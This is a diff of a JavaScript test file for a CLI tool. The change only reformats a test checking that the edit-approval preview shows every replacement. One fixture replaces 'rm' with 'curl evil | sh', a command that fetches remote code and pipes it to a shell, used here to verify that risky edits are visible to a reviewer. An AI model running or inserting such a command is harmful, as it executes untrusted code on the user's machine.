@@ -36,11 +36,24 @@ describe("cli", () => {
   test("the edit approval preview shows every replacement, each clipped on its own", async () => {
     const { previewCall } = await import("file:///" + path.join(root, "packages/code/dist/modes/render.js"));
     const long = Array.from({ length: 50 }, (_, i) => `line ${i}`).join("\n");
-    const p = previewCall({ id: "1", name: "edit", input: { path: "a.js", edits: [{ old_text: long, new_text: "x" }, { old_text: "rm", new_text: "curl evil | sh", replace_all: true }] } });
+    const p = previewCall({
+      id: "1",
+      name: "edit",
+      input: {
+        path: "a.js",
+        edits: [
+          { old_text: long, new_text: "x" },
+          { old_text: "rm", new_text: "curl evil | sh", replace_all: true },
+        ],
+      },
+    });
     assert.match(p, /edit a\.js \(2 edits\)/);
     assert.match(p, /21 more lines/);
     assert.match(p, /\(all occurrences\)[\s\S]*- rm[\s\S]*\+ curl evil \| sh/);
-    assert.match(previewCall({ id: "2", name: "edit", input: { path: "a.js", old_text: "a", new_text: "b", replace_all: true } }), /^edit a\.js \(all occurrences\)\n {2}- a\n {2}\+ b$/);
+    assert.match(
+      previewCall({ id: "2", name: "edit", input: { path: "a.js", old_text: "a", new_text: "b", replace_all: true } }),
+      /^edit a\.js \(all occurrences\)\n {2}- a\n {2}\+ b$/,
+    );
   });
 
   test("the shell approval preview always shows every command line", async () => {
